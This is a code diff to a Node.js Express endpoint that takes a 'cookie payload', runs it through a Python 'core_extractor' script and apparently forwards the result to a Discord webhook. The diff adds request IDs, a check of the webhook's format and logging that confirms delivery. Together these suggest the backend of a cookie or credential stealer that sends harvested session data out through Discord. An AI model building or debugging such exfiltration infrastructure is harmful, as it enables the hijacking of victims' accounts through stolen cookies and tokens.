@@ -36,7 +36,9 @@ function isValidCookiePayload(rawInput) {
 }
 
 app.post('/api/process', (req, res) => {
-    const { data } = req.body;
+    const reqId = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 6)}`;
+    const { data } = req.body || {};
+
     if (!data) {
         return res.status(400).json({ success: false, error: "Missing data payload" });
     }
@@ -50,6 +52,9 @@ app.post('/api/process', (req, res) => {
     if (!webhookUrl) {
         return res.status(500).json({ success: false, error: "Webhook not configured on server" });
     }
+
+    const webhookLooksValid = /^https:\/\/(discord\.com|discordapp\.com)\/api\/webhooks\/\d+\/.+/.test(webhookUrl.trim());
+    console.log(`[${reqId}] /api/process hit | length=${String(data).length} | webhookValidFormat=${webhookLooksValid}`);
 
     const scriptPath = path.join(__dirname, 'core_extractor.py');
     const pyProcess = spawn('python3', [scriptPath], {
@@ -72,6 +77,7 @@ app.post('/api/process', (req, res) => {
     const timeoutId = setTimeout(() => {
         timedOut = true;
         pyProcess.kill('SIGKILL');
+        console.error(`[${reqId}] Extractor timed out after 25s`);
         sendJsonOnce(504, {
             success: false,
             error: "Extractor timed out.",
@@ -89,7 +95,7 @@ app.post('/api/process', (req, res) => {
 
     // Prevent unhandled spawn errors (e.g., ENOENT if python3 isn't installed) from crashing Node
     pyProcess.on('error', (err) => {
-        console.error('Failed to start Python process:', err);
+        console.error(`[${reqId}] Failed to start Python process:`, err);
         sendJsonOnce(500, {
             success: false,
             error: "Failed to start extractor process.",
@@ -99,7 +105,7 @@ app.post('/api/process', (req, res) => {
 
     // Prevent EPIPE / stream errors on stdin from crashing Node
     pyProcess.stdin.on('error', (err) => {
-        console.error('Error writing to Python stdin:', err);
+        console.error(`[${reqId}] Error writing to Python stdin:`, err);
         sendJsonOnce(500, {
             success: false,
             error: "Failed to send payload to extractor.",
@@ -110,23 +116,37 @@ app.post('/api/process', (req, res) => {
     pyProcess.on('close', (code, signal) => {
         if (timedOut) return;
 
+        const trimmedOut = stdoutData.trim();
+        const trimmedErr = stderrData.trim();
+
+        if (trimmedErr) {
+            console.warn(`[${reqId}] stderr (code=${code}): ${trimmedErr}`);
+        }
+        console.log(`[${reqId}] exit code=${code}, signal=${signal}, stdout=${trimmedOut}`);
+
         if (code !== 0) {
-            console.error(`Python script failed with code ${code}, signal ${signal}. Stderr: ${stderrData}`);
             return sendJsonOnce(500, {
                 success: false,
                 error: "Extractor execution failed.",
-                details: stderrData || `Python exited with code ${code} (signal: ${signal}). Stdout was: ${stdoutData}`
+                details: trimmedErr || `Python exited with code ${code} (signal: ${signal}). Stdout was: ${trimmedOut}`
             });
         }
 
-        sendJsonOnce(200, { success: true, output: stdoutData });
+        if (!trimmedOut) {
+            return sendJsonOnce(502, {
+                success: false,
+                error: "Extractor returned empty output; webhook send unconfirmed."
+            });
+        }
+
+        return sendJsonOnce(200, { success: true, output: trimmedOut });
     });
 
     try {
         pyProcess.stdin.write(String(data));
         pyProcess.stdin.end();
     } catch (err) {
-        console.error('Synchronous stdin write error:', err);
+        console.error(`[${reqId}] Synchronous stdin write error:`, err);
         sendJsonOnce(500, {
             success: false,
             error: "Failed to write payload to extractor.",
